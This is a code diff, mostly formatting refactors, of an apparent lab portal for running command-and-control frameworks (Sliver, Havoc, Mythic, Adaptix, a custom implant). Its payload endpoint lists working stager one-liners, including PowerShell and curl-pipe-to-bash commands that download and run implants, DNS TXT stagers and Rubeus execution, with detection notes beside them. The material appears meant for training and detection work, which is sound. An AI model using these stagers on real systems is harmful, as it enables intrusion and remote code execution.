@@ -17,7 +17,7 @@ import socket
 import subprocess
 from concurrent.futures import ThreadPoolExecutor
 from concurrent.futures import TimeoutError as FuturesTimeoutError
-from datetime import datetime, timezone
+from datetime import UTC, datetime
 from pathlib import Path
 from typing import Any
 
@@ -51,13 +51,18 @@ def verify_operator_auth(request: Request) -> None:
     if not token or not hmac.compare_digest(token, api_key):
         raise HTTPException(
             status_code=401,
-            detail="Unauthorized: invalid or missing operator API key (provide X-API-Key or Authorization: Bearer <key>)",
+            detail=(
+                "Unauthorized: invalid or missing operator API key "
+                "(provide X-API-Key or Authorization: Bearer <key>)"
+            ),
         )
 
 
+APP_VERSION = "3.2.0"
+
 app = FastAPI(
     title="C2Stack Flight Control",
-    version="3.2.0",
+    version=APP_VERSION,
     description="Unified Management & Visual Learning Portal for C2Stack",
 )
 
@@ -297,7 +302,9 @@ def run_container_lifecycle(container_id: str, action: str) -> bool:
 
     import subprocess
     try:
-        proc = subprocess.run(["docker", action, container_id], capture_output=True, text=True, timeout=10)
+        proc = subprocess.run(
+            ["docker", action, container_id], capture_output=True, text=True, timeout=10
+        )
         return proc.returncode == 0
     except Exception:
         return False
@@ -311,7 +318,10 @@ def get_container_logs(container_id: str, tail: int = 100) -> str:
 
     import subprocess
     try:
-        proc = subprocess.run(["docker", "logs", "--tail", str(tail), container_id], capture_output=True, text=True, timeout=5)
+        proc = subprocess.run(
+            ["docker", "logs", "--tail", str(tail), container_id],
+            capture_output=True, text=True, timeout=5,
+        )
         out = (proc.stdout or "") + (proc.stderr or "")
         return out if out.strip() else "No recent logs."
     except Exception as e:
@@ -359,7 +369,7 @@ def resolve_host_probe_address() -> str:
     try:
         import struct
 
-        with open("/proc/net/route", "r") as f:  # noqa: SIM115
+        with open("/proc/net/route") as f:  # noqa: SIM115
             for line in f.read().splitlines()[1:]:
                 parts = line.split()
                 if len(parts) >= 3 and parts[1] == "00000000":
@@ -540,7 +550,9 @@ class MythicBuildRequest(BaseModel):
     adjust_filename: bool = Field(True)
     enable_keying: bool = Field(False)
     keying_method: str = Field("Hostname", description="Hostname | Domain | Registry")
-    keying_value: str = Field("", description="Upper-cased at build; Domain compares NETBIOS UserDomainName")
+    keying_value: str = Field(
+        "", description="Upper-cased at build; Domain compares NETBIOS UserDomainName"
+    )
     registry_path: str = Field("")
     registry_value: str = Field("")
     registry_comparison: str = Field("Matches", description="Matches | Contains")
@@ -663,6 +675,7 @@ def ops_mythic_build_status(uuid: str) -> dict[str, Any]:
 def ops_mythic_payload(uuid: str):
     """Download a built Apollo payload through the portal (JWT stays inside)."""
     import re as _re
+
     from fastapi.responses import Response as FastAPIResponse
     if not _re.fullmatch(r"[0-9a-fA-F-]{36}", uuid or ""):
         raise HTTPException(status_code=400, detail="malformed payload uuid")
@@ -797,7 +810,10 @@ def ops_catalogues() -> dict[str, Any]:
 
 
 class DnsDissectRequest(BaseModel):
-    payload_text: str = Field(default="whoami /all", description="Command or message to transmit over DNS TXT")
+    payload_text: str = Field(
+        default="whoami /all",
+        description="Command or message to transmit over DNS TXT",
+    )
     domain_suffix: str = Field(default="c2.lab.local", description="DNS C2 zone suffix")
     session_id: str = Field(default="A3F99B", description="Hex or Base32 session identifier")
 
@@ -885,7 +901,8 @@ def get_status() -> dict[str, Any]:
         # like "via redirector :80" describe internal bindings and are skipped)
         is_port_live = False
         port_key = next(
-            (k for k in ("control", "teamserver", "ui", "dns", "http") if isinstance(meta.get(k), int)),
+            (k for k in ("control", "teamserver", "ui", "dns", "http")
+             if isinstance(meta.get(k), int)),
             None,
         )
         if port_key == "dns":
@@ -901,7 +918,10 @@ def get_status() -> dict[str, Any]:
         elif is_port_live:
             is_running = True
 
-        state = "running" if is_running else (matched_container["state"] if matched_container else "stopped")
+        state = (
+            "running" if is_running
+            else (matched_container["state"] if matched_container else "stopped")
+        )
 
         services_status[svc] = {
             "name": svc.capitalize(),
@@ -914,7 +934,8 @@ def get_status() -> dict[str, Any]:
         }
 
     return {
-        "timestamp": datetime.now(timezone.utc).isoformat(),
+        "version": APP_VERSION,
+        "timestamp": datetime.now(UTC).isoformat(),
         "docker_available": bool(docker_containers),
         "redirector_http_port": _cfg_int('redirector_http_port', 80),
         "victim_redirector_ip": _victim_ip(),
@@ -946,7 +967,12 @@ def container_action(service_name: str, action: str) -> dict[str, Any]:
         )
 
     ok = run_container_lifecycle(target_id, action)
-    return {"status": "ok" if ok else "error", "action": action, "service": service_name, "container_id": target_id}
+    return {
+        "status": "ok" if ok else "error",
+        "action": action,
+        "service": service_name,
+        "container_id": target_id,
+    }
 
 
 @app.get("/api/containers/{service_name}/logs")
@@ -961,7 +987,10 @@ def container_logs(service_name: str, tail: int = 100) -> dict[str, Any]:
         return {
             "service": service_name,
             "status": "unavailable",
-            "logs": f"[{datetime.now(timezone.utc).strftime('%H:%M:%S')}] Service '{service_name}' container not currently found in docker ps.",
+            "logs": (
+                f"[{datetime.now(UTC).strftime('%H:%M:%S')}] Service "
+                f"'{service_name}' container not currently found in docker ps."
+            ),
         }
 
     logs = get_container_logs(target_id, tail=tail)
@@ -984,7 +1013,7 @@ def dissect_dns_tunnel(req: DnsDissectRequest) -> dict[str, Any]:
     raw_bytes = req.payload_text.encode("utf-8")
     # Base32 encode without padding for clean DNS labels
     b32_encoded = base64.b32encode(raw_bytes).decode("ascii").rstrip("=")
-    
+
     # Meridian splits into 36-character chunk labels
     chunk_size = 36
     chunks = [b32_encoded[i : i + chunk_size] for i in range(0, len(b32_encoded), chunk_size)]
@@ -1015,10 +1044,23 @@ def dissect_dns_tunnel(req: DnsDissectRequest) -> dict[str, Any]:
         "wire_protocol": "UDP DNS Port 5353 (Host: 15353)",
         "packets": dissected_packets,
         "educational_notes": [
-            "Why Base32? Base32 uses only A-Z and 2-7, which comply strictly with RFC 1035 case-insensitive DNS hostname characters.",
-            "Why 36-byte chunks? DNS labels cannot exceed 63 bytes. Meridian caps chunks at 36 chars to ensure sequence headers and domain suffix fit comfortably.",
-            "Why UDP 15353? Windows mDNS occupies 5353 on the host; C2Stack maps host UDP 15353 to the container's 5353 port.",
-            "Defensive Detection: High-frequency TXT lookups with high Shannon entropy are prime targets for Sigma rules and Zeek DNS log analysis.",
+            (
+                "Why Base32? Base32 uses only A-Z and 2-7, which comply strictly "
+                "with RFC 1035 case-insensitive DNS hostname characters."
+            ),
+            (
+                "Why 36-byte chunks? DNS labels cannot exceed 63 bytes. Meridian "
+                "caps chunks at 36 chars to ensure sequence headers and domain "
+                "suffix fit comfortably."
+            ),
+            (
+                "Why UDP 15353? Windows mDNS occupies 5353 on the host; C2Stack "
+                "maps host UDP 15353 to the container's 5353 port."
+            ),
+            (
+                "Defensive Detection: High-frequency TXT lookups with high Shannon "
+                "entropy are prime targets for Sigma rules and Zeek DNS log analysis."
+            ),
         ],
     }
 
@@ -1026,68 +1068,138 @@ def dissect_dns_tunnel(req: DnsDissectRequest) -> dict[str, Any]:
 @app.get("/api/payloads")
 def get_payload_studio() -> dict[str, Any]:
     """Return command syntax, delivery one-liners, and detection profiles for all 5 frameworks."""
+    victim_ip = _victim_ip()
+    redirector_port = _cfg_int("redirector_http_port", 80)
+    header_name = _cfg("c2_header_name")
+    header_value = _cfg("c2_header_value")
+    prefixes = _prefixes()
+    dns_domain = _cfg("meridian_dns_domain")
+    adaptix_port = _cfg_int("adaptix_ts_port", 4321)
+    mythic_ui_port = _cfg_int("mythic_ui_port", 7443)
+    meridian_http = f"http://{victim_ip}:{redirector_port}{prefixes['meridian']}"
     return {
         "meridian": {
             "name": "Meridian C2",
-            "description": "Ultra-lightweight, zero-dependency Go implant with dual HTTP & DNS TXT tunneling.",
+            "description": (
+                "Ultra-lightweight, zero-dependency Go implant with dual HTTP & "
+                "DNS TXT tunneling."
+            ),
             "stagers": {
                 "powershell_http": (
-                    f'$wc=New-Object Net.WebClient; $wc.Headers.Add("{_cfg('c2_header_name')}","{_cfg('c2_header_value')}"); '
-                    f'IEX($wc.DownloadString("http://{_victim_ip()}:{_cfg_int('redirector_http_port', 80)}{_prefixes()["meridian"]}"))'
+                    f'$wc=New-Object Net.WebClient; $wc.Headers.Add('
+                    f'"{header_name}","{header_value}"); '
+                    f'IEX($wc.DownloadString("{meridian_http}"))'
                 ),
                 "powershell_dns": (
-                    '$cmd = (Resolve-DnsName -Name "init.' +
-                    _cfg("meridian_dns_domain") +
-                    '" -Type TXT -Server "' + _victim_ip() +
-                    '").Strings; '
+                    '$cmd = (Resolve-DnsName -Name "init.' + dns_domain
+                    + '" -Type TXT -Server "' + victim_ip
+                    + '").Strings; '
                     'IEX([System.Text.Encoding]::UTF8.GetString('
                     '[System.Convert]::FromBase64String($cmd)))'
                 ),
                 "bash_curl": (
-                    f'curl -s -H "{_cfg('c2_header_name')}: {_cfg('c2_header_value')}" '
-                    f'http://{_victim_ip()}:{_cfg_int('redirector_http_port', 80)}{_prefixes()["meridian"]} | bash'
+                    f'curl -s -H "{header_name}: {header_value}" '
+                    f"http://{victim_ip}:{redirector_port}{prefixes['meridian']} | bash"
                 ),
-                "binary_compile": "GOOS=windows GOARCH=amd64 go build -ldflags=\"-s -w\" -o parallax-windows-amd64.exe ./implant",
+                "binary_compile": (
+                    "GOOS=windows GOARCH=amd64 go build -ldflags=\"-s -w\" "
+                    "-o parallax-windows-amd64.exe ./implant"
+                ),
             },
             "detection": {
-                "network": "High-frequency DNS TXT queries (UDP/15353) or HTTP requests carrying custom header.",
-                "host": "Process execution without disk artifacts if using memory staging.",
-                "event_ids": ["Event ID 4688 (Process Creation)", "Sysmon Event ID 22 (DNS Query)"],
+                "network": (
+                    "High-frequency DNS TXT queries (UDP/15353) or HTTP requests "
+                    "carrying custom header."
+                ),
+                "host": (
+                    "Process execution without disk artifacts if using memory staging."
+                ),
+                "event_ids": [
+                    "Event ID 4688 (Process Creation)",
+                    "Sysmon Event ID 22 (DNS Query)",
+                ],
             },
         },
         "sliver": {
             "name": "BishopFox Sliver",
-            "description": "Enterprise-grade Go implant framework supporting in-memory .NET execution, BOFs, and lateral movement.",
+            "description": (
+                "Enterprise-grade Go implant framework supporting in-memory .NET "
+                "execution, BOFs, and lateral movement."
+            ),
             "stagers": {
-                "generate_session": f"sliver > generate --http {_victim_ip()}:{_cfg_int('redirector_http_port', 80)}{_prefixes()['sliver']} --os windows --arch amd64 --save ./implant.exe",
-                "powershell_c2": f'powershell -w hidden -c "IEX(New-Object Net.WebClient).DownloadFile(\'http://{_victim_ip()}:{_cfg_int('redirector_http_port', 80)}{_prefixes()["sliver"]}\', \'$env:TEMP\\svc.exe\'); Start-Process \'$env:TEMP\\svc.exe\'"',
-                "execute_assembly": "sliver (session) > execute-assembly /opt/tools/Rubeus.exe triage",
+                "generate_session": (
+                    f"sliver > generate --http {victim_ip}:{redirector_port}"
+                    f"{prefixes['sliver']} --os windows --arch amd64 "
+                    "--save ./implant.exe"
+                ),
+                "powershell_c2": (
+                    'powershell -w hidden -c "IEX(New-Object Net.WebClient).'
+                    f"DownloadFile('http://{victim_ip}:{redirector_port}"
+                    f"{prefixes['sliver']}', '$env:TEMP\\svc.exe'); "
+                    "Start-Process '$env:TEMP\\svc.exe'\""
+                ),
+                "execute_assembly": (
+                    "sliver (session) > execute-assembly /opt/tools/Rubeus.exe triage"
+                ),
             },
             "detection": {
-                "network": "Configurable HTTP C2 profile, mTLS on port 8888, WireGuard tunneling.",
-                "host": "CLR loading into unmanaged processes via execute-assembly, RWX memory allocations.",
-                "event_ids": ["Sysmon Event ID 7 (Image Loaded - clr.dll)", "Sysmon Event ID 10 (ProcessAccess)"],
+                "network": (
+                    "Configurable HTTP C2 profile, mTLS on port 8888, WireGuard "
+                    "tunneling."
+                ),
+                "host": (
+                    "CLR loading into unmanaged processes via execute-assembly, "
+                    "RWX memory allocations."
+                ),
+                "event_ids": [
+                    "Sysmon Event ID 7 (Image Loaded - clr.dll)",
+                    "Sysmon Event ID 10 (ProcessAccess)",
+                ],
             },
         },
         "havoc": {
             "name": "Havoc C2",
-            "description": "Modern C++ Demon payload featuring indirect syscalls, API hashing, and Ekko/Zilean sleep masking.",
+            "description": (
+                "Modern C++ Demon payload featuring indirect syscalls, API hashing, "
+                "and Ekko/Zilean sleep masking."
+            ),
             "stagers": {
-                "demon_build": "Havoc Client -> Attack -> Payload -> Format: Windows EXE/DLL -> Indirect Syscalls: Enabled -> Sleep Technique: Ekko",
-                "delivery": f'curl -H "{_cfg('c2_header_name')}: {_cfg('c2_header_value')}" http://{_victim_ip()}:{_cfg_int('redirector_http_port', 80)}{_prefixes()["havoc"]} -o payload.exe',
+                "demon_build": (
+                    "Havoc Client -> Attack -> Payload -> Format: Windows EXE/DLL -> "
+                    "Indirect Syscalls: Enabled -> Sleep Technique: Ekko"
+                ),
+                "delivery": (
+                    f'curl -H "{header_name}: {header_value}" '
+                    f"http://{victim_ip}:{redirector_port}{prefixes['havoc']} "
+                    "-o payload.exe"
+                ),
             },
             "detection": {
                 "network": "HTTP/HTTPS heartbeats with custom user-agents and jitter.",
                 "host": "Sleep obfuscation changes thread permissions to RW/RX dynamically.",
-                "event_ids": ["Sysmon Event ID 8 (CreateRemoteThread)", "Sysmon Event ID 1 (Process Creation)"],
+                "event_ids": [
+                    "Sysmon Event ID 8 (CreateRemoteThread)",
+                    "Sysmon Event ID 1 (Process Creation)",
+                ],
             },
         },
         "adaptix": {
             "name": "Adaptix C2",
-            "description": "Go-based post-exploitation teamserver for multiplayer operations with Gopher TCP agent.",
+            "description": (
+                "Go-based post-exploitation teamserver for multiplayer operations "
+                "with Gopher TCP agent."
+            ),
             "stagers": {
-                "client_connect": f"Adaptix Qt GUI Client -> Endpoint: {_victim_ip()}:{_cfg_int('adaptix_ts_port', 4321)} -> User: operator (or headless REST: POST /endpoint/login, see Module 4)",
-                "stager_cmd": f'powershell -c "Invoke-WebRequest -Uri http://{_victim_ip()}:{_cfg_int('redirector_http_port', 80)}{_prefixes()["adaptix"]} -OutFile agent.exe"',
+                "client_connect": (
+                    f"Adaptix Qt GUI Client -> Endpoint: {victim_ip}:{adaptix_port} "
+                    "-> User: operator (or headless REST: POST /endpoint/login, "
+                    "see Module 4)"
+                ),
+                "stager_cmd": (
+                    'powershell -c "Invoke-WebRequest -Uri http://'
+                    f"{victim_ip}:{redirector_port}{prefixes['adaptix']} "
+                    '-OutFile agent.exe"'
+                ),
             },
             "detection": {
                 "network": "Raw TCP/mTLS egress or HTTP sync calls on port 80.",
@@ -1097,11 +1209,30 @@ def get_payload_studio() -> dict[str, Any]:
         },
         "mythic": {
             "name": "Mythic C2",
-            "description": "Multi-agent collaborative framework (Apollo for Windows, Poseidon for Linux/macOS). Latest stable = 3.4.0.61 (v4 ships profiles built-in, not yet GA).",
+            "description": (
+                "Multi-agent collaborative framework (Apollo for Windows, Poseidon "
+                "for Linux/macOS). Latest stable = 3.4.0.61 (v4 ships profiles "
+                "built-in, not yet GA)."
+            ),
             "stagers": {
-                "rest_login": f"POST http://{_victim_ip()}:{_cfg_int('mythic_ui_port', 7443)}/auth with username mythic_admin and the local MYTHIC_ADMIN_PASSWORD from Docker/.env",
-                "payload_build": f"create_c2parameter_instance_webhook -> start_stop_profile_webhook -> createpayload_webhook (payloadDefinition JSON-STRING, build_parameters as LIST; C2 shape: bare callback_host http://{_victim_ip()} + full-path post_uri {_prefixes()['mythic']}/data) -> download exe via GET /direct/download/<uuid>. Verified working incl. keying + COFF; see Docker/mythic/README.md and Module 5.",
-                "ui_url": f"http://{_victim_ip()}:{_cfg_int('mythic_ui_port', 7443)} (REST/psql surface; the browser UI is upstream optional containers we don't ship)",
+                "rest_login": (
+                    f"POST http://{victim_ip}:{mythic_ui_port}/auth with username "
+                    "mythic_admin and the local MYTHIC_ADMIN_PASSWORD from Docker/.env"
+                ),
+                "payload_build": (
+                    "create_c2parameter_instance_webhook -> "
+                    "start_stop_profile_webhook -> createpayload_webhook "
+                    "(payloadDefinition JSON-STRING, build_parameters as LIST; "
+                    "C2 shape: bare callback_host "
+                    f"http://{victim_ip} + full-path post_uri "
+                    f"{prefixes['mythic']}/data) -> download exe via "
+                    "GET /direct/download/<uuid>. Verified working incl. keying + "
+                    "COFF; see Docker/mythic/README.md and Module 5."
+                ),
+                "ui_url": (
+                    f"http://{victim_ip}:{mythic_ui_port} (REST/psql surface; "
+                    "the browser UI is upstream optional containers we don't ship)"
+                ),
             },
             "detection": {
                 "network": "Customizable HTTP profile mimicking common CDN streaming services.",
@@ -1327,7 +1458,7 @@ def _vhost_fields(text: str) -> dict[str, str]:
     conds = re.findall(r"RewriteCond %\{REQUEST_URI\} \^(.+?)\(/\|", text)
     order = ["mythic_uri_prefix", None, "sliver_uri_prefix",
              "havoc_uri_prefix", "adaptix_uri_prefix", "meridian_uri_prefix"]
-    for cond, key in zip(conds, order):
+    for cond, key in zip(conds, order, strict=False):
         if key:
             out[key] = _unescape_apache_literal(cond)
     gate = re.search(
@@ -1371,8 +1502,7 @@ def _observe_live_stack() -> dict[str, str]:
 
     def _rendered(name: str) -> str | None:
         try:
-            with open(os.path.join(lagrender.RENDER_DIR, name),
-                      "r", encoding="utf-8") as fh:
+            with open(os.path.join(lagrender.RENDER_DIR, name), encoding="utf-8") as fh:
                 return fh.read()
         except OSError:
             return None
@@ -1470,7 +1600,7 @@ def get_rendered_configs() -> dict[str, Any]:
                        ("meridian", lagrender.MERIDIAN_CONFIG),
                        ("havoc", lagrender.HAVOC_PROFILE)):
         try:
-            with open(path, "r", encoding="utf-8") as fh:
+            with open(path, encoding="utf-8") as fh:
                 out[name] = {"path": path, "content": fh.read()}
         except OSError:
             out[name] = {"path": path, "content": None,
@@ -1576,7 +1706,10 @@ def ops_task(req: TaskRequest) -> dict[str, Any]:
                 except (TypeError, ValueError) as exc:
                     raise HTTPException(
                         status_code=400,
-                        detail="invalid mythic callback id; expected numeric callback_id or session_id",
+                        detail=(
+                            "invalid mythic callback id; expected numeric "
+                            "callback_id or session_id"
+                        ),
                     ) from exc
             cmd_name = (req.task_command or "shell").strip() or "shell"
             if req.params is None:
@@ -1627,14 +1760,14 @@ def _havoc_alive(session: dict) -> bool:
     if not last:
         return True
     try:
-        from datetime import datetime, timezone
+        from datetime import datetime
         dt = datetime.strptime(str(last), "%d-%m-%Y %H:%M:%S")
-        dt = dt.replace(tzinfo=timezone.utc)
+        dt = dt.replace(tzinfo=UTC)
     except ValueError:
         return True
     sleep = float(session.get("sleep") or 5)
     grace = max(90.0, sleep * 8.0 + 30.0)
-    return (datetime.now(timezone.utc) - dt).total_seconds() < grace
+    return (datetime.now(UTC) - dt).total_seconds() < grace
 
 
 def _adaptix_alive(agent: dict) -> bool:
